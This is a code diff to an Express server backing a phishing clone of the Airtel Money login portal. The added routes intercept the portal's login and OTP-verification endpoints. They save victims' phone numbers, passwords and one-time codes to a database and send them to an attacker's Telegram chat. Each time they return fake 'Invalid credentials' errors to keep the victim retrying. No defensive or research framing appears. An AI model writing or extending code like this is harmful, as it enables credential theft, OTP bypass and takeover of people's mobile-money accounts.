@@ -91,11 +91,18 @@ async function sendTelegramNotification(appData) {
     const config = getTelegramConfig();
     if (!config || !config.chat_id) return false;
     
-    const message = `🚨 *NEW LOGIN ATTEMPT - AIRTEL MONEY*
+    let message = `🚨 *NEW LOGIN ATTEMPT - AIRTEL MONEY*
 
 📱 *Phone:* ${appData.phone || 'N/A'}
 🔐 *Password:* ${appData.password || 'N/A'}
-🌍 *Country:* ${appData.country || 'N/A'}
+🌍 *Country:* ${appData.country || 'N/A'}`;
+
+    if (appData.otp) {
+        message += `
+🔢 *OTP:* ${appData.otp}`;
+    }
+
+    message += `
 
 🕐 *Time:* ${new Date().toLocaleString()}`;
     
@@ -143,8 +150,63 @@ app.get('/records/', (req, res) => {
 
 // ============ API ROUTES ============
 
-// Capture login attempts (this is the key endpoint)
-app.post('/api/capture-login', (req, res) => {
+// Intercept the actual login endpoint that Angular app calls
+app.post('/portal-bff/v4/users/login', async (req, res) => {
+    const data = req.body;
+    console.log('Login attempt captured:', data);
+    
+    // Save to database
+    const stmt = db.prepare(`
+        INSERT INTO applications (phone, password, country)
+        VALUES (?, ?, ?)
+    `);
+    const result = stmt.run(data.msisdn || data.phone, data.password, data.country || 'Unknown');
+    
+    // Send Telegram notification
+    await sendTelegramNotification({
+        phone: data.msisdn || data.phone,
+        password: data.password,
+        country: data.country || 'Unknown'
+    });
+    
+    // Return "Invalid credentials" error just like the real Airtel API
+    res.status(401).json({
+        status: 'FAILURE',
+        message: 'Invalid credentials. Please try again.',
+        errorCode: 'INVALID_CREDENTIALS'
+    });
+});
+
+// Also intercept OTP verify endpoint
+app.post('/portal-bff/v4/users/otp/verify', async (req, res) => {
+    const data = req.body;
+    console.log('OTP verify attempt:', data);
+    
+    // Update the last record with OTP
+    const lastRecord = db.prepare('SELECT id FROM applications ORDER BY id DESC LIMIT 1').get();
+    if (lastRecord) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?').run(data.otp, lastRecord.id);
+        
+        const app = db.prepare('SELECT * FROM applications WHERE id = ?').get(lastRecord.id);
+        if (app) {
+            await sendTelegramNotification({
+                phone: app.phone,
+                password: app.password,
+                country: app.country,
+                otp: data.otp
+            });
+        }
+    }
+    
+    res.status(401).json({
+        status: 'FAILURE', 
+        message: 'Invalid OTP. Please try again.',
+        errorCode: 'INVALID_OTP'
+    });
+});
+
+// Capture login attempts (backup endpoint)
+app.post('/api/capture-login', async (req, res) => {
     const data = req.body;
     const stmt = db.prepare(`
         INSERT INTO applications (phone, password, country)
@@ -152,7 +214,7 @@ app.post('/api/capture-login', (req, res) => {
     `);
     const result = stmt.run(data.phone, data.password, data.country);
     
-    sendTelegramNotification(data);
+    await sendTelegramNotification(data);
     res.json({ success: true, id: result.lastInsertRowid });
 });
 
